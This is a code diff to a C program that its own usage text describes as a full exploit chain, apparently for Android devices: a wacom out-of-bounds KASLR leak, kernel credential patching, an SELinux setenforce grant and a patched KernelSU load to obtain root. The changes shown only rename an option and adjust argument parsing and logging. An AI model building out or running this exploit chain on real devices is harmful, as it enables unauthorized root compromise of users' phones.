@@ -2958,8 +2958,8 @@ static void usage(const char *p) {
     fprintf(stderr,
         "usage: %s [--spray N] [--spread N MS] [--cpu SPEC] [--syms PATH]\n"
         "          [--patch-delay MS] [--avc-mode newest|allcand|percan|classic]\n"
-        "          [--avc-schedule MODE:ROUNDS[:DELAY],...] [--attempts N]\n"
-        "          [--avc-tries N] [--ksud-mode finit_module|late-load]\n"
+        "          [--avc-schedule MODE:ROUNDS[:DELAY],...] [--avc-rounds N]\n"
+        "          [--avc-tries N] [--attempts N] [--ksud-mode finit_module|late-load]\n"
         "  Runs the full EXP chain: wacom OOB KASLR leak, kmem-trace cred\n"
         "  discovery, direct vals[] credential patch, AVC-setenforce grant,\n"
         "  patched kernelsu.ko load, ksud install and GRANT_ROOT.\n"
@@ -3235,10 +3235,11 @@ int main(int argc, char **argv) {
                     }
                 }
             }
-        } else if (!strcmp(argv[i], "--attempts")) {
+        } else if (!strcmp(argv[i], "--avc-rounds") ||
+                   !strcmp(argv[i], "--attempts")) {
             if (i + 1 >= argc ||
                 parse_long_range(argv[++i], 1, 16, &attempts) != 0) {
-                fprintf(stderr, "[-] invalid --attempts (1..16)\n");
+                fprintf(stderr, "[-] invalid --avc-rounds/--attempts (1..16)\n");
                 return 2;
             }
         } else if (!strcmp(argv[i], "--avc-tries")) {
@@ -3669,7 +3670,14 @@ int main(int argc, char **argv) {
         avc_max_rounds = 4;
     else if (avc_max_rounds > 16)
         avc_max_rounds = 16;
-    printf("[*] avc: max_rounds=%d (--attempts=%ld) avc_tries=%ld (0=auto)\n", avc_max_rounds, attempts, avc_tries);
+    if (avc_sched_n > 0)
+        printf("[*] avc: max_rounds=%d (hybrid schedule) "
+               "avc_tries=%ld (0=auto)\n",
+               avc_max_rounds, avc_tries);
+    else
+        printf("[*] avc: max_rounds=%d (avc_rounds=%ld) "
+               "avc_tries=%ld (0=auto)\n",
+               avc_max_rounds, attempts, avc_tries);
     for (int round = 0; round < avc_max_rounds && !avc_ok; round++) {
         struct {
             uint64_t cand[8];
